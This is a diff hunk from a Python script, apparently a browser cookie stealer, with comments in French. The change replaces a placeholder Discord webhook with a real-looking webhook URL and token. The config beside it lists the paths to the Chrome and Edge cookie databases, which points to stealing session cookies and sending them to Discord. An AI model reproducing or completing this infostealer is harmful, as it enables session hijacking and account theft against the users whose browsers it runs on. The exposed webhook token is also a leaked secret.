@@ -10,7 +10,7 @@ from datetime import datetime, timezone
 import urllib.request
 
 # ===================== CONFIG =====================
-WEBHOOK_URL = "https://discord.com/api/webhooks/TON_ID/TON_TOKEN"  # Mets ton webhook ici
+WEBHOOK_URL = "https://discord.com/api/webhooks/1459333637093851282/saAB7vkKDgrnUhx9Sm3xNQApr4hYAqiKp-xm82efMSLFONDwCJtjBleh3De4ad_nX5v3"  # Mets ton webhook ici
 BROWSER_PATHS = {
     "Chrome": os.path.join(os.environ["LOCALAPPDATA"], r"Google\Chrome\User Data\Default\Network\Cookies"),
     "Edge":   os.path.join(os.environ["LOCALAPPDATA"], r"Microsoft\Edge\User Data\Default\Network\Cookies"),
